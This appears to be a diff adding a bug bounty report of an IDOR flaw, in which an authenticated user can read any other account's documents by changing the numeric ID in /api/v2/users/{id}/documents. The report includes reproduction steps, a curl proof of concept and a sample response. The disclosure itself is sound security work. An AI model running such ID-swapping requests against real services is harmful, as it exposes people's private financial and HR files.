@@ -1,0 +1,36 @@
+Title: IDOR on /api/v2/users/{id}/documents allows cross-account document access
+
+Reporter: bugbounty_hunter_99
+Severity (claimed): High
+Program: Internal Bug Bounty
+
+Description:
+The /api/v2/users/{id}/documents endpoint does not validate that the authenticated
+user has permission to access documents belonging to the user ID specified in the
+path parameter. By changing the numeric ID, an authenticated attacker can retrieve
+any user's document list without error.
+
+Steps to reproduce:
+1. Log in as User A (ID: 1001) and capture a valid session token.
+2. GET /api/v2/users/1001/documents — confirms you see your own documents.
+3. Change the path to GET /api/v2/users/1002/documents with the same token.
+4. Documents belonging to User 1002 are returned. No 403 is issued.
+
+Proof of concept:
+curl -H "Authorization: Bearer <userA_token>" \
+  https://api.example.com/api/v2/users/1002/documents
+
+Response:
+{
+  "documents": [
+    {"id": "doc_abc", "name": "Q3_financial_report.pdf", "owner_id": 1002},
+    {"id": "doc_def", "name": "employment_contract.pdf", "owner_id": 1002}
+  ]
+}
+
+Impact:
+Any authenticated user can enumerate and read documents belonging to any other
+account. Documents include sensitive financial records and HR files. Write/delete
+operations on foreign IDs were not tested.
+
+Environment: Production (confirmed)
